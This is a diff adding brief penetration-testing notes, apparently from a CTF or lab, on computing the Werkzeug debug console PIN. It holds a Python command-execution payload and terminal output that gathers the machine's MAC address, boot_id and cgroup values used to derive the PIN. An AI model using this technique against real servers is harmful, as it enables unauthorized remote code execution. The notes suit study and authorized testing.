@@ -87,6 +87,36 @@ PORT     STATE    SERVICE VERSION
 3000/tcp filtered ppp
 ```
 
+
+## console pin
+
+https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/werkzeug
+https://ctftime.org/writeup/17955
+
+__import__('os').popen('whoami').read();
+
+- private_bits
+```
+┌──(kali㉿kali)-[~]
+└─$ cat /sys/class/net/eth0/address
+08:00:27:43:73:bc
+
+>>> print(0x0800274373bc)
+8796751754172
+
+
+-----
+┌──(kali㉿kali)-[~]
+└─$ cat /proc/sys/kernel/random/boot_id
+c3476d0d-d6bf-44fc-8ca2-d67dfa9db008
+
+┌──(kali㉿kali)-[~]
+└─$ cat /proc/self/cgroup              
+0::/user.slice/user-1000.slice/session-7.scope
+                                                
+```
+
+c3476d0d-d6bf-44fc-8ca2-d67dfa9db008session-7.scope
 ## Enumulation
 
 
